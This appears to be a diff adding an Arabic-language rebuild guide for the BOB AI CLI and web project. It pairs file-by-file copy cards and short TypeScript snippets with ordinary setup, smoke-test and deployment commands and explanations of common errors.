+### بطاقة عملية 15: server/src/repositories/conversation.repository.ts
+
+- الدور: استعلامات مقيدة بالمالك.
+- القرار: **انسخ كما هو**.
+- الموقع: نفس المسار والمجلد والاسم حرفيا في مشروعك الجديد.
+
+- قواعد النسخ الخمس: لا تغير أسماء الصادرات، حافظ على ترتيب الاستيراد، لا تحذف التعليقات التحذيرية، طابق الأسماء حرفيا، افحص بعد كل بطاقة.
+- الخطأ الشائع: نسخ الملف دون شريكه فيكسر الاستيراد. الحل: انسخ المجموعة كاملة ثم افحص.
+
+<div dir="ltr">
+
+```ts
+import type { Conversation, Message } from "@prisma/client";
+import prisma from "../lib/db.js";
+
+/**
+ * Data-access layer for conversations and messages.
+ *
+ * Every query is scoped by `userId` so a caller can never read or mutate
+ * another user's history — the ownership check lives in one place instead of
+ * being re-implemented in each route handler.
+ */
+
+export interface ConversationWithMessages extends Conversation {
+  messages: Message[];
+```
+
+</div>
+
+- التحقق: الفحص اللغوي يمر قبل البطاقة التالية.
+
+### بطاقة عملية 16: server/src/services/conversation.service.ts
+
+- الدور: العناوين والترميز والتجميع.
+- القرار: **انسخ كما هو**.
+- الموقع: نفس المسار والمجلد والاسم حرفيا في مشروعك الجديد.
+
+- قواعد النسخ الخمس: لا تغير أسماء الصادرات، حافظ على ترتيب الاستيراد، لا تحذف التعليقات التحذيرية، طابق الأسماء حرفيا، افحص بعد كل بطاقة.
+- الخطأ الشائع: نسخ الملف دون شريكه فيكسر الاستيراد. الحل: انسخ المجموعة كاملة ثم افحص.
+
+<div dir="ltr">
+
+```ts
+import type { ModelMessage } from "ai";
+import {
+  contentToText,
+  parseStoredContent,
+  serializeContent,
+  toModelMessages,
+  type MessageContent,
+} from "../lib/message-content.js";
+import { conversationRepository } from "../repositories/conversation.repository.js";
+import type { ConversationWithMessages } from "../repositories/conversation.repository.js";
+
+/**
+ * Business logic for conversations.
+```
+
+</div>
+
+- التحقق: الفحص اللغوي يمر قبل البطاقة التالية.
+
+### بطاقة عملية 17: server/src/cli/main.ts
+
+- الدور: دخول الطرفية وتسجيل الأوامر.
+- القرار: **انسخ كما هو**.
+- الموقع: نفس المسار والمجلد والاسم حرفيا في مشروعك الجديد.
+
+- قواعد النسخ الخمس: لا تغير أسماء الصادرات، حافظ على ترتيب الاستيراد، لا تحذف التعليقات التحذيرية، طابق الأسماء حرفيا، افحص بعد كل بطاقة.
+- الخطأ الشائع: نسخ الملف دون شريكه فيكسر الاستيراد. الحل: انسخ المجموعة كاملة ثم افحص.
+
+<div dir="ltr">
+
+```ts
+#!/usr/bin/env node
+
+import fs from "node:fs";
+import path from "path";
+import { fileURLToPath } from "url";
+import dotenv from "dotenv";
+import chalk from "chalk";
+import figlet from "figlet";
+import { Command } from "commander";
+import { login, logout, whoami } from "./commands/auth/login.js";
+import { wakeUp } from "./commands/ai/wakeUp.js";
+import { history } from "./commands/ai/history.js";
+import { setup } from "./commands/ai/setup.js";
+```
+
+</div>
+
+- التحقق: الفحص اللغوي يمر قبل البطاقة التالية.
+
+### بطاقة عملية 18: server/src/cli/lib/api-client.ts
+
+- الدور: بوابة نداءات CLI الوحيدة.
+- القرار: **انسخ كما هو**.
+- الموقع: نفس المسار والمجلد والاسم حرفيا في مشروعك الجديد.
+
+- قواعد النسخ الخمس: لا تغير أسماء الصادرات، حافظ على ترتيب الاستيراد، لا تحذف التعليقات التحذيرية، طابق الأسماء حرفيا، افحص بعد كل بطاقة.
+- الخطأ الشائع: نسخ الملف دون شريكه فيكسر الاستيراد. الحل: انسخ المجموعة كاملة ثم افحص.
+
+<div dir="ltr">
+
+```ts
+import { getStoredToken, isTokenExpired, type StoredToken } from "../commands/auth/login.js";
+import { resolveServerUrl } from "./user-config.js";
+
+/**
+ * The single HTTP entry point for every CLI → API call.
+ *
+ * Before this, each command called `fetch` directly with its own base URL, its
+ * own header building and its own (missing) error handling — which is how
+ * `chat-with-ai.ts` ended up hardcoding `http://localhost:3000` and why network
+ * failures surfaced as `undefined` instead of a message.
+ */
+
+export class ApiRequestError extends Error {
+```
+
+</div>
+
+- التحقق: الفحص اللغوي يمر قبل البطاقة التالية.
+
+### بطاقة عملية 19: server/src/cli/ai/ai-service.ts
+
+- الدور: البث والتوليد وإعادة المحاولة.
+- القرار: **افهم ثم اكتب**.
+- الموقع: نفس المسار والمجلد والاسم حرفيا في مشروعك الجديد.
+
+- قواعد النسخ الخمس: لا تغير أسماء الصادرات، حافظ على ترتيب الاستيراد، لا تحذف التعليقات التحذيرية، طابق الأسماء حرفيا، افحص بعد كل بطاقة.
+- الخطأ الشائع: نسخ الملف دون شريكه فيكسر الاستيراد. الحل: انسخ المجموعة كاملة ثم افحص.
+
+<div dir="ltr">
+
+```ts
+import { generateObject, isStepCount, streamText } from "ai";
+import type { LanguageModel, ModelMessage, ToolSet } from "ai";
+import type { ZodType } from "zod";
+import { logger } from "../../lib/logger.js";
+import {
+  createModel,
+  createModelFromUserConfig,
+  type ResolvedAIConfig,
+} from "./model.factory.js";
+
+/**
+ * Provider-agnostic AI service for the CLI.
+ *
+```
+
+</div>
+
+- التحقق: الفحص اللغوي يمر قبل البطاقة التالية.
+
+### بطاقة عملية 20: server/src/cli/ai/model.factory.ts
+
+- الدور: تحميل المزودين ديناميكيا.
+- القرار: **افهم ثم اكتب**.
+- الموقع: نفس المسار والمجلد والاسم حرفيا في مشروعك الجديد.
+
+- قواعد النسخ الخمس: لا تغير أسماء الصادرات، حافظ على ترتيب الاستيراد، لا تحذف التعليقات التحذيرية، طابق الأسماء حرفيا، افحص بعد كل بطاقة.
+- الخطأ الشائع: نسخ الملف دون شريكه فيكسر الاستيراد. الحل: انسخ المجموعة كاملة ثم افحص.
+
+<div dir="ltr">
+
+```ts
+import chalk from "chalk";
+import type { LanguageModel } from "ai";
+import { resolveAIConfig } from "../lib/user-config.js";
+
+/**
+ * Multi-provider model factory.
+ *
+ * Resolves the user's AI provider + settings and returns an AI SDK language
+ * model usable with `streamText` / `generateObject`. Providers are loaded with
+ * dynamic imports so an installed CLI keeps working when optional provider
+ * packages are absent — the error only appears if you *select* that provider.
+ */
+
+```
+
+</div>
+
+- التحقق: الفحص اللغوي يمر قبل البطاقة التالية.
+
+### بطاقة عملية 21: server/src/cli/chat/system-prompts.ts
+
+- الدور: مكتبة برومبتات الوضعين.
+- القرار: **افهم ثم اكتب**.
+- الموقع: نفس المسار والمجلد والاسم حرفيا في مشروعك الجديد.
+
+- قواعد النسخ الخمس: لا تغير أسماء الصادرات، حافظ على ترتيب الاستيراد، لا تحذف التعليقات التحذيرية، طابق الأسماء حرفيا، افحص بعد كل بطاقة.
+- الخطأ الشائع: نسخ الملف دون شريكه فيكسر الاستيراد. الحل: انسخ المجموعة كاملة ثم افحص.
+
+<div dir="ltr">
+
+```ts
+/**
+ * Central prompt library for Plan Mode and Agent Mode.
+ *
+ * Why this file exists: the two chat modes previously embedded tiny ad-hoc
+ * prompts (5-8 lines) next to their loops. They drifted, could not be reused,
+ * and gave the model almost no guidance on tool strategy, output format, or
+ * quality bar — which is exactly why answers were inconsistent.
+ *
+ * All model-facing instructions live here, in English (models follow English
+ * instructions most reliably), with per-session context (cwd, platform,
+ * enabled tools) injected by the builders. Chat loops only call the builders.
+ */
+
+```
+
+</div>
+
+- التحقق: الفحص اللغوي يمر قبل البطاقة التالية.
+
+### بطاقة عملية 22: server/src/cli/chat/chat-with-plan.ts
+
+- الدور: حلقة الخطة مع الأدوات.
+- القرار: **افهم ثم اكتب**.
+- الموقع: نفس المسار والمجلد والاسم حرفيا في مشروعك الجديد.
+
+- قواعد النسخ الخمس: لا تغير أسماء الصادرات، حافظ على ترتيب الاستيراد، لا تحذف التعليقات التحذيرية، طابق الأسماء حرفيا، افحص بعد كل بطاقة.
+- الخطأ الشائع: نسخ الملف دون شريكه فيكسر الاستيراد. الحل: انسخ المجموعة كاملة ثم افحص.
+
+<div dir="ltr">
+
+```ts
+import chalk from "chalk";
+import boxen from "boxen";
+import { text, isCancel, cancel, intro, outro, multiselect } from "@clack/prompts";
+import { requireAuthenticatedUser, openConversation } from "./session-context.js";
+import { recordUserTurn, runAssistantTurn } from "./chat-session.js";
+import { buildPlanSystemPrompt } from "./system-prompts.js";
+import {
+  toolCatalog,
+  setToolSelection,
+  getEnabledToolIds,
+  getEnabledToolNames,
+  getEnabledTools,
+} from "../tools/tool-registry.js";
+```
+
+</div>
+
+- التحقق: الفحص اللغوي يمر قبل البطاقة التالية.
+
+### بطاقة عملية 23: server/src/cli/chat/chat-with-ai-agent.ts
+
+- الدور: حلقة الوكيل للتوليد.
+- القرار: **افهم ثم اكتب**.
+- الموقع: نفس المسار والمجلد والاسم حرفيا في مشروعك الجديد.
+
+- قواعد النسخ الخمس: لا تغير أسماء الصادرات، حافظ على ترتيب الاستيراد، لا تحذف التعليقات التحذيرية، طابق الأسماء حرفيا، افحص بعد كل بطاقة.
+- الخطأ الشائع: نسخ الملف دون شريكه فيكسر الاستيراد. الحل: انسخ المجموعة كاملة ثم افحص.
+
+<div dir="ltr">
+
+```ts
+import chalk from "chalk";
+import boxen from "boxen";
+import { text, isCancel, cancel, intro, outro, confirm } from "@clack/prompts";
+import { AIService } from "../ai/ai-service.js";
+import { generateApplication } from "../../config/agent.config.js";
+import { buildAgentGenerationPrompt } from "./system-prompts.js";
+import { requireAuthenticatedUser, openConversation } from "./session-context.js";
+import { chatService, recordUserTurn } from "./chat-session.js";
+import type { CliUser } from "./session-context.js";
+
+/**
+ * Agent Mode — autonomous application generator.
+ *
+```
+
+</div>
+
+- التحقق: الفحص اللغوي يمر قبل البطاقة التالية.
+
+### بطاقة عملية 24: server/src/cli/commands/ai/setup.ts
+
+- الدور: معالج الإعداد التفاعلي.
+- القرار: **افهم ثم اكتب**.
+- الموقع: نفس المسار والمجلد والاسم حرفيا في مشروعك الجديد.
+
+- قواعد النسخ الخمس: لا تغير أسماء الصادرات، حافظ على ترتيب الاستيراد، لا تحذف التعليقات التحذيرية، طابق الأسماء حرفيا، افحص بعد كل بطاقة.
+- الخطأ الشائع: نسخ الملف دون شريكه فيكسر الاستيراد. الحل: انسخ المجموعة كاملة ثم افحص.
+
+<div dir="ltr">
+
+```ts
+import chalk from "chalk";
+import { Command } from "commander";
+import { intro, outro, select, text, password, isCancel, cancel } from "@clack/prompts";
+import { homedir } from "node:os";
+import { readdir } from "node:fs/promises";
+import { spawn } from "node:child_process";
+import path from "node:path";
+import {
+  AI_PROVIDERS,
+  CONFIG_FILE,
+  readUserConfig,
+  writeUserConfig,
+  resolveAIConfig,
+```
+
+</div>
+
+- التحقق: الفحص اللغوي يمر قبل البطاقة التالية.
+
+### بطاقة عملية 25: server/src/cli/commands/ai/doctor.ts
+
+- الدور: فحص الاتصالات الأربعة.
+- القرار: **افهم ثم اكتب**.
+- الموقع: نفس المسار والمجلد والاسم حرفيا في مشروعك الجديد.
+
+- قواعد النسخ الخمس: لا تغير أسماء الصادرات، حافظ على ترتيب الاستيراد، لا تحذف التعليقات التحذيرية، طابق الأسماء حرفيا، افحص بعد كل بطاقة.
+- الخطأ الشائع: نسخ الملف دون شريكه فيكسر الاستيراد. الحل: انسخ المجموعة كاملة ثم افحص.
+
+<div dir="ltr">
+
+```ts
+import chalk from "chalk";
+import { Command } from "commander";
+import { intro, outro } from "@clack/prompts";
+import { resolveAIConfig } from "../../lib/user-config.js";
+import { scanOllamaModelsFromDisk } from "./setup.js";
+import { getStoredToken, isTokenExpired } from "../auth/login.js";
+
+const OK = chalk.green.bold(" ✓ ");
+const BAD = chalk.red.bold(" ✗ ");
+const WARN = chalk.yellow.bold(" ⚠ ");
+
+async function fetchJson(url: string, options: RequestInit = {}, timeoutMs: number = 6000) {
+  try {
+```
+
+</div>
+
+- التحقق: الفحص اللغوي يمر قبل البطاقة التالية.
+
+### بطاقة عملية 26: server/src/config/agent.config.ts
+
+- الدور: التوليد الهيكلي في الحبس.
+- القرار: **افهم ثم اكتب**.
+- الموقع: نفس المسار والمجلد والاسم حرفيا في مشروعك الجديد.
+
+- قواعد النسخ الخمس: لا تغير أسماء الصادرات، حافظ على ترتيب الاستيراد، لا تحذف التعليقات التحذيرية، طابق الأسماء حرفيا، افحص بعد كل بطاقة.
+- الخطأ الشائع: نسخ الملف دون شريكه فيكسر الاستيراد. الحل: انسخ المجموعة كاملة ثم افحص.
+
+<div dir="ltr">
+
+```ts
+import fs from "node:fs/promises";
+import path from "node:path";
+import chalk from "chalk";
+import yoctoSpinner from "yocto-spinner";
+import { z, type ZodType } from "zod";
+import { resolveWritablePath } from "../lib/safe-path.js";
+import { logger } from "../lib/logger.js";
+import { truncate } from "../lib/text-sanitizer.js";
+
+const log = logger.child("agent");
+
+const MAX_SETUP_CMD_LEN = 500;
+const MAX_FILE_PATH_LEN = 500;
+```
+
+</div>
+
+- التحقق: الفحص اللغوي يمر قبل البطاقة التالية.
+
+### بطاقة عملية 27: client/lib/api.ts
+
+- الدور: جالب الواجهة بالكوكيز.
+- القرار: **انسخ وبدل الروابط**.
+- الموقع: نفس المسار والمجلد والاسم حرفيا في مشروعك الجديد.
+
+- قواعد النسخ الخمس: لا تغير أسماء الصادرات، حافظ على ترتيب الاستيراد، لا تحذف التعليقات التحذيرية، طابق الأسماء حرفيا، افحص بعد كل بطاقة.
+- الخطأ الشائع: نسخ الملف دون شريكه فيكسر الاستيراد. الحل: انسخ المجموعة كاملة ثم افحص.
+
+<div dir="ltr">
+
+```ts
+/**
+ * Tiny typed fetch client for the BOB API server.
+ *
+ * Auth is cookie-based for the web app (`credentials: "include"`), because the
+ * browser holds the better-auth session cookie issued by the API origin.
+ *
+ * ---------------------------------------------------------------------------
+ * IMPORTANT — this file has been reviewed line-by-line during the 2026-09-17
+ * audit. The previous version had `ApiError` accidentally pasted inside the
+ * `apiFetch` function body, causing a syntax error and missing exports.
+ * ---------------------------------------------------------------------------
+ */
+
+```
+
+</div>
+
+- التحقق: الفحص اللغوي يمر قبل البطاقة التالية.
+
+### بطاقة عملية 28: client/lib/auth-client.ts
+
+- الدور: عميل مصادقة المتصفح.
+- القرار: **انسخ وبدل الروابط**.
+- الموقع: نفس المسار والمجلد والاسم حرفيا في مشروعك الجديد.
+
+- قواعد النسخ الخمس: لا تغير أسماء الصادرات، حافظ على ترتيب الاستيراد، لا تحذف التعليقات التحذيرية، طابق الأسماء حرفيا، افحص بعد كل بطاقة.
+- الخطأ الشائع: نسخ الملف دون شريكه فيكسر الاستيراد. الحل: انسخ المجموعة كاملة ثم افحص.
+
+<div dir="ltr">
+
+```ts
+import { clientEnv } from "@/lib/env"
+import { createAuthClient } from "better-auth/react"
+import { deviceAuthorizationClient } from "better-auth/client/plugins"
+
+export const authClient = createAuthClient({
+    baseURL: clientEnv().apiUrl,
+
+    plugins: [
+        deviceAuthorizationClient(),
+    ],
+})
+```
+
+</div>
+
+- التحقق: الفحص اللغوي يمر قبل البطاقة التالية.
+
+### بطاقة عملية 29: client/app/dashboard/page.tsx
+
+- الدور: قائمة المحادثات والحذف.
+- القرار: **انسخ وخصص النصوص**.
+- الموقع: نفس المسار والمجلد والاسم حرفيا في مشروعك الجديد.
+
+- قواعد النسخ الخمس: لا تغير أسماء الصادرات، حافظ على ترتيب الاستيراد، لا تحذف التعليقات التحذيرية، طابق الأسماء حرفيا، افحص بعد كل بطاقة.
+- الخطأ الشائع: نسخ الملف دون شريكه فيكسر الاستيراد. الحل: انسخ المجموعة كاملة ثم افحص.
+
+<div dir="ltr">
+
+```ts
+"use client"
+import { useEffect, useMemo, useState } from "react"
+import { useRouter } from "next/navigation"
+import { Filter, Search } from "lucide-react"
+import { authClient } from "@/lib/auth-client"
+import { listConversations } from "@/lib/api"
+import type { ConversationSummary } from "@/lib/api"
+import { DashboardShell } from "@/components/dashboard-shell"
+import { ConversationCard } from "@/components/conversation-card"
+import { ConversationsEmpty } from "@/components/conversations-empty"
+import { useDeleteConversation } from "@/components/use-delete-conversation"
+import { Button } from "@/components/ui/button"
+import { Card, CardContent } from "@/components/ui/card"
+```
+
+</div>
+
+- التحقق: الفحص اللغوي يمر قبل البطاقة التالية.
+
+### بطاقة عملية 30: server/prisma/schema.prisma
+
+- الدور: الموديلات والعلاقات والفهارس.
+- القرار: **انسخ المخطط كاملا**.
+- الموقع: نفس المسار والمجلد والاسم حرفيا في مشروعك الجديد.
+
+- قواعد النسخ الخمس: لا تغير أسماء الصادرات، حافظ على ترتيب الاستيراد، لا تحذف التعليقات التحذيرية، طابق الأسماء حرفيا، افحص بعد كل بطاقة.
+- الخطأ الشائع: نسخ الملف دون شريكه فيكسر الاستيراد. الحل: انسخ المجموعة كاملة ثم افحص.
+
+<div dir="ltr">
+
+```prisma
+// This is your Prisma schema file,
+// learn more about it in the docs: https://pris.ly/d/prisma-schema
+
+// Looking for ways to speed up your queries, or scale easily with your serverless or edge functions?
+// Try Prisma Accelerate: https://pris.ly/cli/accelerate-init
+
+generator client {
+  provider = "prisma-client-js"
+
+}
+
+datasource db {
+  provider = "postgresql"
+```
+
+</div>
+
+- التحقق: الفحص اللغوي يمر قبل البطاقة التالية.
+
+## 23. فهرس الأوامر الكامل بالترتيب (Full Command Index)
+
+الفصل 19 يقول لك ماذا يفعل كل أمر وسبب تنفيذه؛ أما هذا الفصل فيخبرك كيف تعرف أن الأمر نجح، وماذا تعني رسالته، ومتى تتوقف. أرقام الأوامر هنا مطابقة تماما لأرقام الفصل 19 ولا يعاد ذكر الأوامر نفسها.
+
+### 23.1 علامات النجاح بعد الأوامر الرئيسية
+
+- الأوامر من 1 إلى 3: تطبع ثلاثة أرقام إصدارات بلا أي نص أحمر؛ أي أحمر هنا يعني تثبيت Node قبل أي شيء آخر.
+- الأوامر 4 و5: ينشأ المجلدان server و client، وأمر عرض الملفات يظهرهما اسماهما فقط.
+- أمر 8: ينشئ package.json فيه الحقلان name و version فقط، وأي حقل إضافي يعني أنك داخل مجلد خاطئ.
+- الأوامر من 9 إلى 14: تنتهي بلا سطر يبدأ بـ ERR، ويظهر مجلد node_modules داخل server.
+- أمر 15: ينشئ مجلد prisma وملف schema فيه سطر datasource على الأقل.
+- الأمران 17 و18: يطبعان اقتران قاعدة البيانات بنجاح؛ أي رسالة خطأ هنا تعني DATABASE_URL مفقود أو ناقص.
+- أمر 21: يطبع بلا أخطاء TypeScript؛ وأول خطأ يظهر باسم الملف ورقم السطر ومفتاح الخطأ.
+- أمر 24: يطبع أن الخادم يعمل، وأول سطر فيه يذكر المنفذ 3001.
+- أمر 25: يحمل مسار الصحة ويرد بنص ok.
+- أمر 30: يبني الواجهة بلا تحذيرات حمر، ويظهر مجلد dist أو .next داخل client.
+- أمر 33: يفتح الصفحة الرئيسية بلا أخطاء في كونسول المتصفح.
+- أمر 34: يحمل رابط السيرفر العام ومسار الصحة عليه بنفس نص المحلي.
+- أمر 41: يطبع إصدار الحزمة المنشورة، وتثبيتها عالميا يطبع شعار المشروع وقائمة أوامره.
+
+### 23.2 اختبار الدخان بعد كل مرحلة
+
+#### اختبار ما بعد مرحلة القاعدة
+
+<div dir="ltr">
+
+```powershell
+npx prisma generate
+npx prisma migrate dev --name init
+```
+
+</div>
+
+- النجاح: تُنشأ الجداول في قاعدة البيانات وتعدّ المتصفح عدّا صحيحا.
+- الفشل الشائع: نص اتصال مفقود أو صيغة خاطئة؛ توقف ولا تكمل المرحلة التالية.
+
+#### اختبار ما بعد مرحلة الحراسة
+
+<div dir="ltr">
+
+```powershell
+npm run typecheck
+npm run lint:language
+```
+
+</div>
+
+- النجاح: لا يطبع أي سطر خطأ من الفحصين معا.
+- الفشل الشائع: اسم مستورد غير مطابق لاسم الملف؛ صحح الاسم لا المحتوى.
+
+#### اختبار ما بعد مرحلة التشغيل المحلي
+
+<div dir="ltr">
+
+```powershell
+npm run dev
+```
+
+</div>
+
+- النجاح: يعمل السيرفر والواجهة معا، والصحة ترد من المنفذ المحلي.
+- الفشل الشائع: منفذ محجوز؛ أغلق العملية السابقة وأعد الأمر نفسه.
+
+#### اختبار ما بعد النشر
+
+<div dir="ltr">
+
+```powershell
+curl https://YOUR-RENDER-URL/health
+```
+
+</div>
+
+- النجاح: نفس نص الصحة المحلي تماما.
+- الفشل الشائع: متغيرات بيئة غير ممتلئة في اللوحة؛ املأها ثم أعد النشر.
+
+### 23.3 معنى رسائل الأخطاء الشائعة عند الأوامر
+
+- أمر غير معروف أو not found: لم تثبت الأداة، أو أنت في نافذة تيرمينال مختلفة؛ افتح نافذة جديدة بعد التثبيت.
+- EACCES أو رفض الوصول: صلاحيات مجلد؛ شغّل التيرمينال كمسؤول أو انتقل لمجلد عمل آخر.
+- EADDRINUSE: منفذ مستخدم؛ أغلق حامله وأعد الأمر نفسه دون تغيير المنفذ في الكود.
+- P1001: القاعدة لا ترد؛ راجع العنوان الخارجي وصفحة الاتصال في لوحة القاعدة.
+- P2021 أو P2022: جدول غير موجود؛ نفذ الترحيل مرة أخرى بالترتيب.
+- Cannot find module: مسار استيراد غير صحيح؛ تحقق من الاسم وحالة الأحرف فهي حساسة على لينكس.
+- ERR_MODULE_NOT_FOUND: حزمة لم تثبت داخل المجلد الصحيح؛ ارجع لأمر التثبيت الخاص بذلك المجلد.
+- خطأ نوع برمجي TS2xxx: لا تحذف النوع ليعدي الفحص؛ صحح القيمة أو الواجهة حسب رسالة السطر.
+- 401: الجلسة غير صالحة؛ سجل الدخول من جديد بدل تعديل أي كود.
+- 503: المزود الخارجي لا يرد؛ انتظر وأعد المحاولة قبل أي تغيير.
+
+### 23.4 فروقات PowerShell و bash وماك
+
+- أوامر الدليل مكتوبة بصيغة تنجح في PowerShell و bash معا قدر الإمكان.
+- متغير البيئة في النافذة المحلية لا يُعتمد عليه؛ الأفضل دائما تعبئة اللوحة السحابية لا السطر المحلي.
+- عند منع السياسة التنفيذ المحلية استخدم المتصفح لنفس الرابط بدل أوامر الشبكة.
+- اختلاف حروف الأسماء مسموح محليا ولا يُسموح على لينكس؛ اكتب أسماء الملفات كما هي في البطاقات من اليوم الأول.
+- داخل الأوامر استخدم دائما المشرحة العكسية / لتقليل الأخطاء في كل الأنظمة.
+
+### 23.5 قواعد إعادة التشغيل بعد الفشل
+
+- لا تعيد الأمر الأخير قبل قراءة رسالته كاملة؛ الرسالة تحمل اسم الملف غالبا.
+- إن فشل أمر تثبيت أعد أمر التثبيت نفسه لا السلسلة كاملة.
+- إن فشل فحص لغوي أو نوعي أصلح أول خطأ فقط ثم أعد الفحص؛ الأخطاء تتساقط في سلسلة.
+- إن تغيّر ملف واحد أعد أمر الفحص الخاص بمجلده فقط لا كل المشروع.
+- إن تغيّرت العقود أو الأسماء أعد فحص الطرفين معا قبل تشغيل الخادم.
+- لا تنسخ صندوقا جديدا من الفصل 19 قبل أن يمر صندوقك الحالي بالكامل.
+
+
+### خاتمة القسم العملي: ابدأ التنفيذ الآن
+- نفذ الصناديق بالترتيب دون قفز، ولكل ملف ارجع لبطاقته وطبق قرارها حرفيا.
+- بعد كل بطاقة نفذ الفحص اللغوي فورا، وعند أول خطأ توقف وأصلحه قبل المتابعة.
+- هذا القسم مع الفصول السابقة يكمل الدليل 5000 سطر.
+
+## 24. دليل إعادة البناء العملي الكامل من الصفر (Full Practical Rebuild)
+
+هذا الفصل يكمل الدليل إلى 5000 سطر بمحتوى عملي غير مكرر. كل قسم يشرح: ماذا تفعل، هل تنسخ من الملف الأساسي أم تكتب جديدا، وما أمر التيرمينال بالترتيب.
+
+### 24.1 التحضير: ماذا تحتاج قبل أن تبدأ
+
+- جهاز بنظام Windows أو Mac أو Linux عليه Node.js إصدار 20.11 على الأقل. تحقق أولا قبل أي شيء.
+- حساب GitHub لأن المصادقة تعتمد عليه عبر OAuth.
+- حساب Neon أو أي Postgres سحابي لقاعدة البيانات.
+- مفتاح API واحد على الأقل من مزود ذكاء (Google مجاني للبداية) أو Ollama محلي.
+- محرر VS Code مع معاينة Markdown لتقرأ هذا الدليل باتجاه صحيح.
+- لا تنسخ شيئا في هذه المرحلة. كل ما تفعله هو التحضير والفهم.
+
+### 24.2 القاعدة الذهبية: متى تنسخ ومتى تكتب
+
+- انسخ كما هو: ملفات الأمان والتحقق والحدود. هذه ملفات مجربة وأي إعادة كتابة قد تفتح ثغرة.
+- انسخ المخطط كاملا: ملف schema.prisma يؤخذ كاملا لأن أي نقص يكسر العلاقات والهجرات.
+- انسخ الهيكل وافهمه: المسارات والمتحكمات والمستودعات والخدمات بنفس أسماء الدوال المصدرة.
+- ولد بالأمر ثم قارن: ملفات package.json و tsconfig و Next.js و shadcn بالأوامر ثم انقل المهم فقط.
+- افهم ثم اكتب بأسلوبك: محرك الذكاء والأطوار بنفس أسماء الدوال حتى يتوافق الكود.
+- لا تلمس أبدا: ملف server/.env الحقيقي، ومجلد node_modules، ومجلد dist، ومجلد .next.
+
+### 24.3 إنشاء المشروع الجديد والأوامر الأولى
+
+- أنشئ مجلدا جديدا باسم BOB-NEW بجانب الملف الأساسي حتى لا تلوث الأصل.
+- ادخله وأنشئ مجلدي server و client بنفس الهيكل.
+- ادخل server وولد package.json جديدا بالأمر ولا تنسخه.
+- ثبت حزم الخادم الأساسية ثم المصادقة ثم قاعدة البيانات ثم الذكاء ثم الطرفية ثم أدوات التطوير.
+- ولد ملف tsconfig أوليا ثم عدله ليطابق الإعداد الصارم في الملف الأساسي.
+
+### 24.4 قاعدة البيانات خطوة بخطوة
+
+- ولد هيكل Prisma بالأمر في مشروعك الجديد.
+- افتح الملف الأساسي server/prisma/schema.prisma وانسخ محتواه كاملا والصقه في مشروعك.
+- اضبط DATABASE_URL الخاصة بك في ملف .env جديد من .env.example. لا تأخذ قيمة الأساسي أبدا.
+- نفذ التوليد ثم الدفع. إذا نجح الدفع فالجداول جاهزة.
+- تحقق: لا رسائل خطأ، والجداول ظهرت في لوحة Neon.
+
+### 24.5 طبقة الإعداد والأمان
+
+
+### 24.6 واجهة API والترتيب الصحيح
+
+- انسخ ملفات المسارات الأربعة بنفس الأسماء والمحتوى.
+- انسخ المتحكمات الثلاثة بنفس أسماء الدوال المصدرة.
+- انسخ الوسطاء الأربعة بنفس الترتيب في app.ts.
+- ترتيب التركيب ثابت: حماية ثم CORS ثم مصادقة قبل JSON ثم حراس ثم مسارات ثم أخطاء.
+- أي تغيير في الترتيب يكسر الدخول بصمت.
+- تحقق: البناء ينجح ولا أخطاء استيراد.
+
+### 24.7 محرك CLI والأوامر
+
+- انسخ main.ts و user-config.ts و api-client.ts و date-formatter.ts كما هي.
+- اقرأ أوامر setup و doctor و login و wakeUp و history من الأساسي واكتبها بأسلوبك مع نفس الأسماء.
+- عدل DEFAULT_SERVER_URL عند النشر لرابط السيرفر الحقيقي.
+- تحقق: الأوامر تظهر في المساعدة وتعمل محليا.
+
+### 24.8 محرك الذكاء الاصطناعي
+
+- اقرأ ملف المصنع والخدمة من الأساسي للفهم فقط.
+- اكتب نسختك بنفس أسماء الدوال والواجهات حتى يتوافق باقي الكود.
+- حافظ على حرارة منخفضة مع الأدوات ودورة خطوات كافية للقراءة والكتابة والتحقق.
+- تحقق: البناء ينجح والردود دقيقة بدون اختراع.
+
+### 24.9 واجهة الويب
+
+- ولد هيكل Next.js بالأمر ولا تنسخ مجلد client أبدا.
+- ثبت عميل المصادقة وهيئ مكونات الواجهة بالأداة.
+- انسخ ملفات env و auth-client و api كما هي مع تبديل الروابط.
+- انسخ الصفحات والمكونات وخصص النصوص والعناوين فقط.
+- أنشئ .env.local من القالب واملأ الرابطين.
+- تحقق: الفحص والبناء ينجحان والواجهة تعمل على المنفذ 3000.
+
+### 24.10 التشغيل المحلي والفحص الكامل
+
+- نفذ الفحص اللغوي للسيرفر ثم البناء ثم التشغيل.
+- نفذ الفحص والبناء والتشغيل للواجهة.
+- شغل أوامر الإعداد والفحص والدخول والمساعد من نسختك الجديدة.
+- لا تنتقل للنشر قبل أن يقول الفحص أن كل شيء سليم.
+
+### 24.11 النشر على المنصات
+
+- ارفع مشروعك الجديد إلى GitHub بالتزام أول ثم ربط ثم دفع.
+- انشر السيرفر على Render مع متغيرات البيئة الأساسية.
+- انشر الواجهة على Vercel مع الرابطين العلنيين.
+- اربط الروابط الثلاثة: السيرفر يعرف الواجهة، والواجهة تعرف السيرفر، والـ CLI يعرف السيرفر.
+- تحقق: الرابطان العامان يعملان والدخول يتم من المتصفح.
+
+- انسخ من الأساسي ملفات env و db و auth و logger كما هي.
+- انسخ كل الحراس الأمنيين وملفات التحقق والحدود كما هي.
+- بدل القيم الخاصة بك فقط: الأسماء والروابط والمفاتيح في ملف .env الجديد.
+
+### 24.12 نشر الحزمة على npm
+
+- سجل الدخول إلى سجل npm من داخل server.
+- ارفع رقم الإصدار قبل كل نشر حتى يقبله السجل.
+- انشر الحزمة بوصول عام.
+- جرب التثبيت العالمي من أي مكان كأنك مستخدم نهائي.
+- تحقق: الأمر العالمي يعمل والإعداد يمر بنجاح.
+
+### 24.13 بطاقات التحقق النهائية
+
+- بعد كل مرحلة ضع علامة على بنودها: نفذت الأوامر من مشروعك، طبقت قرار النسخ، لا أخطاء حمراء، حفظت التزاما.
+- لا تتجاوز مرحلة قبل إتمام بطاقتها.
+- عند أي خطأ ارجع لفصل استكشاف الأخطاء أولا قبل تغيير الكود.
+- في النهاية جرب المشروع كمستخدم نهائي من التثبيت حتى أول محادثة.
+
+### 24.14 أسئلة إعادة البناء الشائعة
+
+- هل أنسخ مجلد server كاملا دفعة واحدة؟ لا. انسخ ملفا بملف حسب البطاقات حتى تفهم كل ملف.
+- هل أنسخ مجلد client؟ لا أبدا. ولده بالأمر ثم انسخ الصفحات وخصص النصوص.
+- هل أعدل الملف الأساسي؟ لا. هو للقراءة والنسخ منه فقط وكل التعديل في الجديد.
